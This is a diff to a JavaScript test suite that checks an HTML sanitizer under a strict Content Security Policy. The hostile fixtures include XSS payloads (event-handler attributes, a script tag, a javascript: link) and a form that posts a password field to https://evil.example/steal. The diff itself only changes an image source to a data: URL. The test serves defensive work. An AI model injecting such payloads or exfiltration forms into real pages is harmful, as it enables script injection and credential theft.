@@ -158,12 +158,14 @@ describe("CSP enforced: zero violations while parsing hostile input (safe-fragme
     if (IS_CHROMIUM) expect(doc.querySelectorAll("iframe")).toHaveLength(0);
   });
 
-  // safe-fragment#18. The policy and the notes are the ones of the page the report came from (the Orrery's strict frame).
+  // safe-fragment#18. The policy and the notes are the ones of the page the report came from (the Orrery's strict frame),
+  // except that the image is a `data:` URL: the results are inserted into the live frame below, and a relative `src`
+  // that survives the profile would be a real `img-src` request there (safe-fragment#6), which is not what is measured.
   const HANDLER_POLICY =
     "default-src 'none'; script-src 'self'; style-src 'self'; img-src 'self' data:; connect-src 'self'; base-uri 'none'; form-action 'none'; object-src 'none'; require-trusted-types-for 'script'; trusted-types dompurify";
   const HANDLER_NOTES = [
     '<h3>Q3 planning</h3><p>Big <strong>news</strong>: <a href="https://example.com/news">read more</a> or <a href="javascript:alert(0)">click here</a>.</p>\n' +
-      '<img src="x" alt="tracking pixel" onerror="alert(1)">\n<script>alert(2)</script>\n' +
+      '<img src="data:image/gif;base64,R0lGODlhAQABAAAAACwAAAAAAQABAAA=" alt="tracking pixel" onerror="alert(1)">\n<script>alert(2)</script>\n' +
       '<svg onload="alert(3)" width="10" height="10"><circle r="4"/></svg>\n<p onclick="alert(4)">A paragraph with a click handler.</p>',
     '<form action="https://evil.example/steal"><input name="pw" autofocus onfocus="alert(5)"><button formaction="https://evil.example/steal">Send</button></form><p>Then some <em>harmless</em> text.</p>',
   ];
